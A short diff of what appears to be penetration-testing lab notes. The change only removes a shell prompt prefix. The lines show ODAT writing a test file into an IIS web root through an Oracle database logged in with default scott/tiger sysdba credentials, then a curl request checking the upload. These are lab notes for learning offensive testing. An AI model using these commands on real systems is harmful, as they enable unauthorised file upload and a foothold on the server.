@@ -264,8 +264,8 @@ Linux:	/var/www/html
 Windows:	C:\inetpub\wwwroot
 
 TESTING UPLOAD FUNCTIONALITY EX.:
-[/htb]$ echo "Oracle File Upload Test" > testing.txt
-[/htb]$ odat utlfile -s 10.129.204.235 -d XE -U scott -P tiger --sysdba --putFile C:\\inetpub\\wwwroot testing.txt ./testing.txt
+[]$ echo "Oracle File Upload Test" > testing.txt
+[]$ odat utlfile -s 10.129.204.235 -d XE -U scott -P tiger --sysdba --putFile C:\\inetpub\\wwwroot testing.txt ./testing.txt
 
 Then we can test if the file upload approach worked with curl:
 []$ curl -X GET http://10.129.204.235/testing.txt
